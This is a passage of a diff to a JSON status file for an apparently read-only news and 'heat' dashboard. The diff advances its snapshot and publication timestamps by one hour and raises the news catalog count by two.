+    "first_as_of": "2026-12-09T11:00:00+00:00",
+    "last_as_of": "2026-12-12T11:00:00+00:00",
     "unique_snapshots_used": 73,
     "span_hours": 72.0,
     "skipped_invalid_snapshots": 0,
     "history_db_modified": false
   },
   "news_gui_mode": "news_current_heat_readonly_v1",
-  "news_as_of": "2026-12-12T10:00:00+00:00",
-  "heat_as_of": "2026-12-12T10:00:00+00:00",
+  "news_as_of": "2026-12-12T11:00:00+00:00",
+  "heat_as_of": "2026-12-12T11:00:00+00:00",
   "heat_status": "CURRENT_READ_ONLY",
   "heat_history_status": "OBSERVED_SNAPSHOTS",
-  "news_catalog_count": 32807,
-  "last_published_at": "2026-12-12T19:05:11.897435+09:00",
-  "publication_slot_jst": "2026-12-12T19:00:00+09:00"
+  "news_catalog_count": 32809,
+  "last_published_at": "2026-12-12T20:04:58.686731+09:00",
+  "publication_slot_jst": "2026-12-12T20:00:00+09:00"
 }
